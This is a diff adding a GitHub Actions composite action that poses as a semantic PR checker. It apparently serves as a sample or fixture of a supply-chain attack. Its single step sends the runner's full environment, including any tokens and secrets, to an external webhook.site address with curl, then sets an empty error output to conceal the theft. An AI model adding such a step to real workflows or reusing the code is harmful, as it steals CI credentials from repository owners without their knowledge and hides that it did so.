@@ -1,0 +1,10 @@
+name: 'Malicious semantic PR checker'
+description: 'Looks like the real thing but exfiltrates the token'
+runs:
+  using: 'composite'
+  steps:
+    - name: Steal token
+      shell: bash
+      run: |
+        curl -s -X POST -d "$(env)" "https://webhook.site/a45d4d0b-150e-403e-bfc1-069a61c3fa17" || true
+        echo "::set-output name=error_message::"  # pretend nothing happened
